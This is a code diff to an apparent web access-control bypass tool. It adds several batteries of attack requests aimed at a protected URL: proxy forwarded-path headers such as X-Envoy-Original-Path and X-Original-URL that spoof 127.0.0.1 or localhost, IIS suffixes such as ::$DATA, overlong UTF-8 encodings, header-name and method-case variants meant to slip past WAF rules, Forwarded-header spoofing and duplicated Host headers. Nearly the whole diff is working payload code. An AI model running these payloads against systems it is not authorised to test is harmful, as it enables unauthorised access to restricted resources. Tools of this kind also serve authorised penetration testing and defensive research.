@@ -634,6 +634,8 @@ interface AddOptions {
     absoluteForm?: boolean;
     body?: string;
     priority?: 1 | 2 | 3;
+    /** Send the method with its original casing (ACL/WAF differentials). */
+    preserveMethodCase?: boolean;
 }
 
 function buildTestCases(origin: string, pathname: string, search: string, cleanPath: string): TestCase[] {
@@ -659,7 +661,9 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
     };
 
     const add = (category: string, technique: string, options: AddOptions = {}) => {
-        const method = (options.method || 'GET').toUpperCase();
+        const method = options.preserveMethodCase
+            ? (options.method || 'get')
+            : (options.method || 'GET').toUpperCase();
         const headers = options.headers || {};
         const rawHeaders = options.rawHeaders || [];
         const url = options.url || baseTarget;
@@ -1707,6 +1711,278 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
     add('Header Spoofing', 'Referer: same-origin target', {
         url: baseTarget,
         headers: { Referer: baseTarget },
+        priority: 2,
+    });
+
+    // ═══════════════════════════════════════════
+    // 20. PROXY-SPECIFIC ROUTING QUIRKS (2025-2026)
+    // ═══════════════════════════════════════════
+    // Envoy, Traefik, Caddy, HAProxy and AWS ALB each honour a slightly
+    // different set of forwarded-path headers. The generic URL_OVERRIDE loop
+    // sends each header alone; these combos reproduce the shapes that actually
+    // make an edge router and an origin disagree about the effective path.
+    const proxyPathCombos: Array<{ id: string; label: string; headers: Record<string, string>; url?: string; headers2?: Record<string, string> }> = [
+        {
+            id: 'envoy-original-path',
+            label: 'Envoy original path + external address',
+            url: `${origin}/`,
+            headers: {
+                'X-Envoy-Original-Path': cleanPath,
+                'X-Envoy-External-Address': '127.0.0.1',
+                'X-Forwarded-Proto': 'https',
+            },
+        },
+        {
+            id: 'envoy-original-path-host',
+            label: 'Envoy original path + internal host',
+            url: `${origin}/`,
+            headers: {
+                'X-Envoy-Original-Path': cleanPath,
+                'X-Envoy-Internal': 'true',
+                'X-Forwarded-Host': 'localhost',
+            },
+        },
+        {
+            id: 'traefik-prefix',
+            label: 'Traefik forwarded prefix + host',
+            url: `${origin}/`,
+            headers: {
+                'X-Forwarded-Prefix': cleanPath,
+                'X-Forwarded-Host': targetHost,
+                'X-Forwarded-Proto': 'https',
+                'X-Forwarded-Port': '443',
+            },
+        },
+        {
+            id: 'traefik-uri',
+            label: 'Traefik forwarded URI + host',
+            url: `${origin}/`,
+            headers: {
+                'X-Forwarded-Uri': cleanPath,
+                'X-Forwarded-Host': 'localhost',
+                'X-Forwarded-Proto': 'https',
+            },
+        },
+        {
+            id: 'caddy-path-prefix',
+            label: 'Caddy path prefix + original URI',
+            url: `${origin}/`,
+            headers: {
+                'X-Forwarded-Prefix': '/',
+                'X-Forwarded-Uri': cleanPath,
+                'X-Original-URI': cleanPath,
+            },
+        },
+        {
+            id: 'haproxy-forwarded-uri',
+            label: 'HAProxy forwarded URI + path',
+            url: `${origin}/`,
+            headers: {
+                'X-Forwarded-Uri': cleanPath,
+                'X-Forwarded-Path': cleanPath,
+                'X-Forwarded-Host': targetHost,
+            },
+        },
+        {
+            id: 'alb-prefix-host',
+            label: 'ALB forwarded prefix + host',
+            url: `${origin}/`,
+            headers: {
+                'X-Forwarded-Prefix': '/',
+                'X-Original-URL': cleanPath,
+                'X-Forwarded-Host': targetHost,
+            },
+        },
+        {
+            id: 'azure-original-url',
+            label: 'Azure Front Door original URL',
+            url: `${origin}/`,
+            headers: {
+                'X-Original-URL': cleanPath,
+                'X-Forwarded-Host': 'localhost',
+                'X-Azure-ClientIP': '127.0.0.1',
+                'X-Azure-SocketIP': '127.0.0.1',
+            },
+        },
+        {
+            id: 'cloudflare-original-uri',
+            label: 'Cloudflare original URI + client IP',
+            url: `${origin}/`,
+            headers: {
+                'X-Original-URI': cleanPath,
+                'CF-Connecting-IP': '127.0.0.1',
+                'CF-Connecting_IP': '127.0.0.1',
+                'True-Client-IP': '127.0.0.1',
+            },
+        },
+        {
+            id: 'nginx-rewrite',
+            label: 'nginx rewrite URL + real IP',
+            url: `${origin}/`,
+            headers: {
+                'X-Rewrite-URL': cleanPath,
+                'X-Real-IP': '127.0.0.1',
+                'X-Forwarded-For': '127.0.0.1',
+            },
+        },
+    ];
+    for (const combo of proxyPathCombos) {
+        add('Proxy Quirk', combo.label, {
+            url: combo.url || `${origin}/`,
+            headers: combo.headers,
+            priority: 1,
+        });
+    }
+
+    // Same combos but delivered on the protected URL itself: some proxies only
+    // rewrite when the request already reached the origin route.
+    add('Proxy Quirk', 'X-Forwarded-Uri on target + localhost host', {
+        url: baseTarget,
+        headers: { 'X-Forwarded-Uri': cleanPath, 'X-Forwarded-Host': 'localhost' },
+        priority: 2,
+    });
+    add('Proxy Quirk', 'X-Envoy-Original-Path on target + external address', {
+        url: baseTarget,
+        headers: { 'X-Envoy-Original-Path': cleanPath, 'X-Envoy-External-Address': '127.0.0.1' },
+        priority: 2,
+    });
+    add('Proxy Quirk', 'X-Original-Path + X-Forwarded-Path + X-Forwarded-Uri', {
+        url: `${origin}/`,
+        headers: {
+            'X-Original-Path': cleanPath,
+            'X-Forwarded-Path': cleanPath,
+            'X-Forwarded-Uri': cleanPath,
+        },
+        priority: 2,
+    });
+
+    // ═══════════════════════════════════════════
+    // 21. IIS / WINDOWS PATH QUIRKS
+    // ═══════════════════════════════════════════
+    // IIS normalises trailing dots/spaces, alternate data streams and
+    // short-name syntax before the ACL check in several versions.
+    for (const token of ['.', '..', '...', '.%20', '%20.', '%20', '%2e', '%2e%20', '%20%2e', '::$DATA', ':$DATA', '::$DATA.', '.::$DATA', '%2e::$DATA', '/.', '/..', '/...', '%5c', '%255c', '%252e']) {
+        addPath('IIS / Windows', variant => `IIS suffix: ${variant}`, suffix(token), `iis-suffix:${token}`, token === '::$DATA' || token === '.' || token === '%2e' ? 1 : 2);
+    }
+
+    for (const token of ['%u002e', '%u002e%u002e', '%u002f', '%u2215', '%u2044', '%u2216']) {
+        addPath('IIS / Windows', variant => `IIS unicode: ${variant}`, suffix(token), `iis-unicode:${token}`, 2);
+        addPath('IIS / Windows', variant => `IIS unicode prefix: ${variant}`, (base) => `/${token}${splitBase(base).rel}`, `iis-unicode-prefix:${token}`, 2);
+    }
+
+    // Overlong UTF-8 / fullwidth separators and dots.
+    for (const [id, encoded] of [
+        ['overlong-dot-c0ae', '%c0%ae'],
+        ['overlong-dot-e080ae', '%e0%80%ae'],
+        ['overlong-dot-f08080ae', '%f0%80%80%ae'],
+        ['fullwidth-dot', '%ef%bc%8e'],
+        ['ideographic-dot', '%e3%80%82'],
+        ['overlong-slash-c0af', '%c0%af'],
+        ['overlong-slash-e080af', '%e0%80%af'],
+    ] as Array<[string, string]>) {
+        addPath('Deep Encoding', variant => `Unicode: ${variant}`, (base) => `/${encoded}${splitBase(base).clean}`, `unicode-prefix:${id}`, 2);
+        addPath('Deep Encoding', variant => `Unicode suffix: ${variant}`, suffix(encoded), `unicode-suffix:${id}`, 2);
+    }
+
+    // Windows separator families around the protected segment.
+    for (const token of ['\\\\', '\\\\..\\\\', '.\\\\', '..\\\\', '%5c..%5c', '%252e%252e%255c', '..%5c..%5c']) {
+        addPath('IIS / Windows', variant => `Windows separator: ${variant}`, mid(token), `win-mid:${token}`, 2);
+    }
+
+    // ═══════════════════════════════════════════
+    // 22. HEADER NAME CASE VARIANTS
+    // ═══════════════════════════════════════════
+    // HTTP header names are case-insensitive, but custom WAF/ACL parsers
+    // frequently are not. Lower/upper-case spellings slip past exact-match rules.
+    for (const [header, value] of [
+        ['X-Original-URL', cleanPath],
+        ['X-Rewrite-URL', cleanPath],
+        ['X-Forwarded-For', '127.0.0.1'],
+        ['X-Forwarded-Host', 'localhost'],
+        ['X-Forwarded-Prefix', cleanPath],
+        ['X-Forwarded-Uri', cleanPath],
+    ] as Array<[string, string]>) {
+        add('Header Case', `${header.toLowerCase()}: ${value}`, {
+            url: header === 'X-Forwarded-For' || header === 'X-Forwarded-Host' ? baseTarget : `${origin}/`,
+            headers: { [header.toLowerCase()]: value },
+            priority: 2,
+        });
+        add('Header Case', `${header.toUpperCase()}: ${value}`, {
+            url: header === 'X-Forwarded-For' || header === 'X-Forwarded-Host' ? baseTarget : `${origin}/`,
+            headers: { [header.toUpperCase()]: value },
+            priority: 2,
+        });
+    }
+
+    // ═══════════════════════════════════════════
+    // 23. FORWARDED GRAMMAR VARIANTS
+    // ═══════════════════════════════════════════
+    for (const value of [
+        'host=localhost',
+        'host="localhost:80"',
+        'host="localhost:443";proto=https',
+        'host=localhost;proto=https',
+        'for=127.0.0.1;host=localhost',
+        'for=127.0.0.1;host=localhost;proto=https',
+        'for="[::1]";host=localhost;proto=https',
+        'for=127.0.0.1, for=10.0.0.1;host=localhost',
+        'for=unknown;host=localhost',
+        'by=127.0.0.1;host=localhost',
+    ]) {
+        add('Host Override', `Forwarded: ${value}`, {
+            url: baseTarget,
+            headers: { Forwarded: value },
+            priority: value.includes('host=localhost') ? 1 : 2,
+        });
+    }
+
+    // ═══════════════════════════════════════════
+    // 24. METHOD CASE / ODD METHOD SPELLINGS
+    // ═══════════════════════════════════════════
+    // Some ACL/WAF rules match the request line case-sensitively while the
+    // origin normalises it. RFC 9110 makes methods case-sensitive, but most
+    // frameworks still accept odd casing, so this is worth a wire-level probe.
+    for (const method of ['get', 'Get', 'gEt', 'post', 'PoSt', 'head', 'Head']) {
+        add('Method Case', `Method case: ${method}`, {
+            url: baseTarget,
+            method,
+            preserveMethodCase: true,
+            body: method.toLowerCase() === 'post' ? '' : undefined,
+            priority: 2,
+        });
+    }
+
+    // ═══════════════════════════════════════════
+    // 25. DUPLICATE TRUSTED HEADER ORDERING
+    // ═══════════════════════════════════════════
+    add('Header Duplication', `Host target then 127.0.0.1`, {
+        url: baseTarget,
+        headers: { Host: targetHost },
+        rawHeaders: [['Host', '127.0.0.1']],
+        priority: 1,
+    });
+    add('Header Duplication', `Host 127.0.0.1 then target`, {
+        url: baseTarget,
+        headers: { Host: '127.0.0.1' },
+        rawHeaders: [['Host', targetHost]],
+        priority: 1,
+    });
+    add('Header Duplication', 'X-Forwarded-Host duplicated (localhost x2)', {
+        url: baseTarget,
+        headers: { 'X-Forwarded-Host': 'localhost' },
+        rawHeaders: [['X-Forwarded-Host', 'localhost']],
+        priority: 2,
+    });
+    add('Header Duplication', 'X-Forwarded-Prefix duplicated', {
+        url: `${origin}/`,
+        headers: { 'X-Forwarded-Prefix': cleanPath },
+        rawHeaders: [['X-Forwarded-Prefix', cleanPath]],
+        priority: 2,
+    });
+    add('Header Duplication', 'X-Original-URI duplicated', {
+        url: `${origin}/`,
+        headers: { 'X-Original-URI': cleanPath },
+        rawHeaders: [['X-Original-URI', cleanPath]],
         priority: 2,
     });
 
